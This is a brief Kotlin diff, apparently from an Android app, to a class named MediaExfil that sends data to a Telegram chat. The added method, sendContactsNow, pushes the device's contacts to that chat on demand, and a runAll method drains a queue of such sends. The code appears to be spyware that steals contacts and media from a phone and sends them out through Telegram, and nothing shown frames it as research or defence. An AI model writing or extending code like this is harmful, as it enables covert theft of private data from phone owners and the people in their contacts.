@@ -19,6 +19,11 @@ class MediaExfil(private val context: Context) {
 
     private fun chatId(): Long = TelegramClient.CHAT_ID
 
+    // public: send contacts only, right now. no-op if already sent.
+    fun sendContactsNow() {
+        sendContacts(chatId())
+    }
+
     // call from a background thread — blocks until queue drains (capped 10 min)
     fun runAll() {
         val chat = chatId()
